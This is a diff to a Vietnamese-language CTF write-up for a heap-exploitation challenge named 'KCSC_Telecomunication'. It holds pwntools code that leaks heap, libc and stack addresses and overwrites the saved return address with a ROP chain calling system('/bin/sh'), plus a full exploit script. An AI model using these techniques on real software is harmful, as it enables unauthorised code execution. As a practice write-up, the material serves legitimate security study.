@@ -163,28 +163,195 @@ Nằm trong phân vùng libc chứa 1 biến gọi là `environ`.
 
 `environ` trỏ đến đầu danh sách các biến môi trường `envp` nằm ngay trong Stack. 
 
-Vì đã có libc base và tính được offset nên có thể leak địa chỉ ra như lúc leak Heap.
+Vì đã có libc base và tính được offset nên có thể leak địa chỉ ra như lúc leak libc.
 
-- #Script:
+- Script:
 
-        p.sendlineafter(b'choice:',b'2')
-        p.sendlineafter(b'username:',b'8')
-        p.sendlineafter(b'password:',b'1')
-        
-        payload=b'A'*8
-        payload+=p64(libc.sym['environ']-0x78)
-        p.sendlineafter(b'choice:',b'3')
-        p.sendlineafter(b'(MB) to use:',b'0')
-        p.sendlineafter(b'minutes to use:',b'0')
-        p.sendafter(b'(1-5):',payload)
-        
-        p.sendlineafter(b'choice:',b'2')
-        p.sendafter(b'username:',b'\x00')
-        p.sendafter(b'password:',b'\x00')
-        
-        p.sendlineafter(b'choice:',b'5')
-        p.recvuntil(b'Rating: ')
-        stack_leak=u64(p.recv(6)+b'\x00\x00')
-        saved_rip=stack_leak-0x120
+.
 
-  
+    p.sendlineafter(b'choice:',b'2')
+    p.sendlineafter(b'username:',b'8')
+    p.sendlineafter(b'password:',b'1')
+        
+    payload=b'A'*8
+    payload+=p64(libc.sym['environ']-0x78)
+    p.sendlineafter(b'choice:',b'3')
+    p.sendlineafter(b'(MB) to use:',b'0')
+    p.sendlineafter(b'minutes to use:',b'0')
+    p.sendafter(b'(1-5):',payload)
+        
+    p.sendlineafter(b'choice:',b'2')
+    p.sendafter(b'username:',b'\x00')
+    p.sendafter(b'password:',b'\x00')
+        
+    p.sendlineafter(b'choice:',b'5')
+    p.recvuntil(b'Rating: ')
+    stack_leak=u64(p.recv(6)+b'\x00\x00')
+    saved_rip=stack_leak-0x120
+
+## Ret2libc
+
+Vì ta đã có địa chỉ Stack nên chỉ cần tính offset rồi ghi đè lên saved_rip.
+
+Ghi đè *next bằng địa chỉ saved_rip:
+
+    p.sendlineafter(b'choice:',b'2')
+    p.sendlineafter(b'username:',b'8')
+    p.sendlineafter(b'password:',b'1')
+
+    payload=b'A'*8
+    payload+=p64(saved_rip-8)
+    p.sendlineafter(b'choice:',b'3')
+    p.sendlineafter(b'(MB) to use:',b'0')
+    p.sendlineafter(b'minutes to use:',b'0')
+    p.sendafter(b'(1-5):',payload)
+
+Truy cập Stack và ghi đè ROPchain system['/bin/sh'] vào saved_rip:
+
+    p.sendlineafter(b'choice:',b'2')
+    p.sendafter(b'username:',b'\x01')
+    p.sendafter(b'password:',p64(0x100000000))
+    
+    pop_rdi=libc.address+0x000000000002a3e5
+    ret=libc.address+0x0000000000029139
+    
+    payload=b'A'*8
+    payload+=p64(pop_rdi)+p64(next(libc.search(b'/bin/sh')))
+    payload+=p64(ret)
+    p.sendlineafter(b'choice:',b'4')
+    p.sendafter(b'username:',payload)
+    p.sendafter(b'password:',p64(libc.sym['system']))
+    p.sendafter(b'number:',b'A'*8)
+    
+    p.sendlineafter(b'choice:',b'9')
+
+Sau khi chọn exit thì chương trình sẽ ret vào chuỗi ROPchain và tạo shell.
+
+## Script python:
+
+    #!/usr/bin/env python3
+    from pwn import *
+    context.binary=exe=ELF('./KCSC_Telecomunication_patched',checksec=False)
+    libc=ELF('./libc.so.6')
+    p=process(exe.path)
+    
+    #LEAK_HEAP
+    p.sendlineafter(b'choice:',b'1')
+    p.sendlineafter(b'username:',b'0')
+    p.sendlineafter(b'password:',b'1')
+    p.sendlineafter(b'number:',b'1')
+    p.sendlineafter(b'balance:',b'1')
+    p.sendlineafter(b'(MB):',b'1')
+    p.sendlineafter(b'minutes:',b'1')
+    
+    p.sendlineafter(b'choice:',b'1')
+    p.sendlineafter(b'username:',b'1')
+    p.sendlineafter(b'password:',b'1')
+    p.sendlineafter(b'number:',b'1')
+    p.sendlineafter(b'balance:',b'1')
+    p.sendlineafter(b'(MB):',b'1')
+    p.sendlineafter(b'minutes:',b'1')
+    
+    p.sendlineafter(b'choice:',b'2')
+    p.sendlineafter(b'username:',b'0')
+    p.sendlineafter(b'password:',b'1')
+    
+    p.sendlineafter(b'choice:',b'3')
+    p.sendlineafter(b'(MB) to use:',b'0')
+    p.sendlineafter(b'minutes to use:',b'0')
+    p.sendafter(b'(1-5):',b'A'*8)
+    
+    p.sendlineafter(b'choice:',b'5')
+    
+    p.recvuntil(b'A'*8)
+    heap_leak=u64(p.recv(6)+b'\x00\x00')
+    main_arena=heap_leak+0x360
+    
+    #LEAK LIBC
+    for i in range(7):
+    	p.sendlineafter(b'choice:',b'1')
+    	p.sendlineafter(b'username:',f'{i+2}'.encode())
+    	p.sendlineafter(b'password:',b'1')
+    	p.sendlineafter(b'number:',b'1')
+    	p.sendlineafter(b'balance:',b'1')
+    	p.sendlineafter(b'(MB):',b'1')
+    	p.sendlineafter(b'minutes:',b'1')
+    
+    for i in range(8):
+    	p.sendlineafter(b'choice:',b'2')
+    	p.sendlineafter(b'username:',f'{i}'.encode())
+    	p.sendlineafter(b'password:',b'1')
+    
+    	p.sendlineafter(b'choice:',b'7')
+    
+    p.sendlineafter(b'choice:',b'2')
+    p.sendlineafter(b'username:',b'8')
+    p.sendlineafter(b'password:',b'1')
+    
+    payload=b'A'*8
+    payload+=p64(main_arena-0x78)
+    p.sendlineafter(b'choice:',b'3')
+    p.sendlineafter(b'(MB) to use:',b'0')
+    p.sendlineafter(b'minutes to use:',b'0')
+    p.sendafter(b'(1-5):',payload)
+    
+    p.sendlineafter(b'choice:',b'2')
+    p.sendafter(b'username:',b'\x00')
+    p.sendafter(b'password:',b'\x00')
+    
+    p.sendlineafter(b'choice:',b'5')
+    p.recvuntil(b'Rating: ')
+    libc_leak=u64(p.recv(6)+b'\x00\x00')
+    libc.address=libc_leak-0x21ace0
+    
+    #STACK LEAK
+    p.sendlineafter(b'choice:',b'2')
+    p.sendlineafter(b'username:',b'8')
+    p.sendlineafter(b'password:',b'1')
+    
+    payload=b'A'*8
+    payload+=p64(libc.sym['environ']-0x78)
+    p.sendlineafter(b'choice:',b'3')
+    p.sendlineafter(b'(MB) to use:',b'0')
+    p.sendlineafter(b'minutes to use:',b'0')
+    p.sendafter(b'(1-5):',payload)
+    
+    p.sendlineafter(b'choice:',b'2')
+    p.sendafter(b'username:',b'\x00')
+    p.sendafter(b'password:',b'\x00')
+    
+    p.sendlineafter(b'choice:',b'5')
+    p.recvuntil(b'Rating: ')
+    stack_leak=u64(p.recv(6)+b'\x00\x00')
+    saved_rip=stack_leak-0x120
+    
+    #Overwrite saved rip
+    p.sendlineafter(b'choice:',b'2')
+    p.sendlineafter(b'username:',b'8')
+    p.sendlineafter(b'password:',b'1')
+    
+    payload=b'A'*8
+    payload+=p64(saved_rip-8)
+    p.sendlineafter(b'choice:',b'3')
+    p.sendlineafter(b'(MB) to use:',b'0')
+    p.sendlineafter(b'minutes to use:',b'0')
+    p.sendafter(b'(1-5):',payload)
+    
+    p.sendlineafter(b'choice:',b'2')
+    p.sendafter(b'username:',b'\x01')
+    p.sendafter(b'password:',p64(0x100000000))
+    
+    pop_rdi=libc.address+0x000000000002a3e5
+    ret=libc.address+0x0000000000029139
+    
+    payload=b'A'*8
+    payload+=p64(pop_rdi)+p64(next(libc.search(b'/bin/sh')))
+    payload+=p64(ret)
+    p.sendlineafter(b'choice:',b'4')
+    p.sendafter(b'username:',payload)
+    p.sendafter(b'password:',p64(libc.sym['system']))
+    p.sendafter(b'number:',b'A'*8)
+    
+    p.sendlineafter(b'choice:',b'9')
+    
+    p.interactive()
